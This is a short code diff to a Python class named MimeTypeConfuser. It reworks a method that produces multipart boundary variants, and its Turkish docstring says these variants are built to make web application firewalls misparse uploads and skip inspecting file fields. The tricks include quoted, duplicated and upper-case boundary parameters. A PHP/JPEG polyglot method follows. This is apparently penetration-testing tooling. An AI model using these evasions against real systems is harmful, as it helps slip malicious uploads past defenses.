@@ -703,15 +703,25 @@ class MimeTypeConfuser:
 
 
 
-    def multipart_boundary_variants(self, boundary: str = "WebSecureBoundary") -> List[str]:
-        """Return boundary string variants that may confuse WAF multipart parsers."""
+    def multipart_boundary_variants(self, boundary: str = "WebSecureBoundary") -> List[Tuple[str, str]]:
+        """WAF multipart ayrıştırıcısını şaşırtan ``(header_param, body_boundary)`` çiftleri.
+
+        ``header_param`` Content-Type'a ``multipart/form-data; <header_param>`` olarak
+        yazılır; gövde ``body_boundary`` ile bölünür. Sunucu (RFC 2046 ayrıştırıcıları)
+        parametreyi normalize edip gövdeyi doğru okur; literal okuyan WAF ise ayraçları
+        bulamaz ve dosya alanını denetleyemez:
+
+        * tırnaklı değer (RFC-geçerli; WAF tırnağı ayracın parçası sanır)
+        * sondaki boşluk (ayrıştırıcılar kırpar)
+        * çift ``boundary=`` parametresi (WAF ilkini, çoğu sunucu sonuncuyu alır)
+        * parametre adı büyük harf (ad case-insensitive)
+        """
+        decoy = boundary + "Decoy"
         return [
-            boundary,
-            boundary + " ",
-            '"' + boundary + '"',
-            boundary.upper(),
-            "----" + boundary,
-            boundary + "\r\n",
+            (f'boundary="{boundary}"', boundary),
+            (f"boundary={boundary} ", boundary),
+            (f"boundary={decoy}; boundary={boundary}", boundary),
+            (f"BOUNDARY={boundary}", boundary),
         ]
 
     def polyglot_php_jpeg(self) -> bytes:
